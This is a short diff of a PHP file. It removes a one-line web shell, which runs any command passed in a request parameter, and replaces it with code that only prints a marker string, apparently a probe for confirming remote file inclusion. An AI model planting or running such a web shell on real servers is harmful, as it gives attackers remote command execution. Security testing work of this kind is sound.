@@ -1,1 +1,3 @@
-<?php system($_REQUEST['cmd']); ?>
+<?php
+echo "RFI_CONFIRMED_12345";
+?>
